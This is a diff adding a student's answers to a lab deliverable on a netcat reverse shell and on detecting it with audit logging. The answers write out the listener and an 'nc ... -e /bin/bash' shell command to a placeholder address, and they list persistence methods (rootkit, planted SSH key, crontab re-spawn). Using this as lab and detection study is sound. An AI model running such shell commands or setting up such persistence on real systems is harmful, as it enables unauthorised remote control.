@@ -38,6 +38,10 @@ Deliverable 10
 This is the screenshot of my 3 logs. (the last one is shortened because of how long it was  
 <img width="809" height="579" alt="{5A5E5E0D-54D3-4C8A-A982-689BEC7B0FB1}" src="https://github.com/user-attachments/assets/6b3e6b37-15c0-4e7a-9f14-fc31b61ffcb5" />
   
-Deliverable 11
-
-
+Deliverable 11  
+1: When you run "nc -lvp 8001" on the attacker's computer, netcat opens a port and waits for a connection to occur. When the victim of this attack runs the "nc "ip address" 8001", it connects to that port. After the connection is established, netcat bridges the connection between machines. If the victim runs the "nc "ip address" 8001 -e /bin/bash" command, the shell then runs on the victim's machine, and the attacker only sees the output, where they can then type commands remotely. 
+2: Without the "-e" its only a text channel, and commands cannot be run. With the "-e /bin/bash" part of the command, netcat executes bash commands and puts them into the victim's network as if they were typing them on their machine.  
+3: When the attacker uses the "echo "password is 1337"> FakeEvidenceHere.txt" command, it shows the attacker has the capability of executing commands. The file is created in the current directory that is on the victim's machine   
+4: You could install a rootkit. You could leave an SSH key to log in without needing a password. You could add a crontab entry that reestablishes the shell on reboot.   
+5: It captures the time which records exactly when the bash command was executed, and its valuable because you could correlate one attack with others based on the time. The UID is recorded that ran the command, it could provide a clue on what accounts are compromised. It tracks the PID of the bash, and you can use this to identify any child processes that were spawned by the shell. The PPID is also recorded, which could indicate that (in our case) netcat was a contributor and a shell may have been spawned.  
+6: yes the current rules would detect it because the first rule monitors for executions of /bin/bash via the execve syscall, regardless of the port. I would add a rule that monitors for netcat itself or add rules for other shell binaries.  
